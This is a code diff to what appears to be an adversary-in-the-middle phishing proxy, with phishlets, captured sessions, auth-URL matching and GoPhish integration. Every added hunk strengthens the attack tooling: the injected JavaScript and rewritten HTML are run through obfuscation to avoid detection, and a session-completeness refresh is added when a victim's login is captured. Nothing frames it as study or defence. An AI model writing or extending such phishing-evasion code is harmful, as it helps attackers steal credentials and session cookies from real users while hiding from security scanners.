@@ -288,6 +288,9 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 							} else {
 								log.Warning("js_inject: script not found: '%s'", js_id)
 							}
+							if lvl := p.cfg.GetJSObfuscation(); lvl != "" && lvl != "off" {
+								d_body = ObfuscateJS(d_body, lvl)
+							}
 							resp := goproxy.NewResponse(req, "application/javascript", 200, string(d_body))
 							return req, resp
 						} else {
@@ -313,6 +316,9 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 									dynamic_redirect_js = strings.ReplaceAll(dynamic_redirect_js, "{session_id}", s.Id)
 									d_body += dynamic_redirect_js + "\n\n"
 								}
+							}
+							if lvl := p.cfg.GetJSObfuscation(); lvl != "" && lvl != "off" {
+								d_body = ObfuscateJS(d_body, lvl)
 							}
 							resp := goproxy.NewResponse(req, "application/javascript", 200, string(d_body))
 							return req, resp
@@ -900,6 +906,7 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 						for _, au := range pl.authUrls {
 							if au.MatchString(req.URL.Path) {
 								s.Finish(true)
+								p.refreshSessionCompleteness(s)
 								break
 							}
 						}
@@ -1102,6 +1109,7 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 							log.Error("database: %v", err)
 						}
 						s.Finish(false)
+						p.refreshSessionCompleteness(s)
 
 						if p.cfg.GetGoPhishAdminUrl() != "" && p.cfg.GetGoPhishApiKey() != "" {
 							rid, ok := s.Params["rid"]
@@ -1537,6 +1545,9 @@ func (p *HttpProxy) patchUrls(pl *Phishlet, body []byte, c_type int) []byte {
 	}
 	// --- url_rewrites phishlet key applied after sub_filters ---
 	body = p.ApplyUrlRewrites(pl, body)
+	if p.cfg.GetHTMLObfuscation() {
+		body = ObfuscateHTML(body)
+	}
 	return body
 }
 
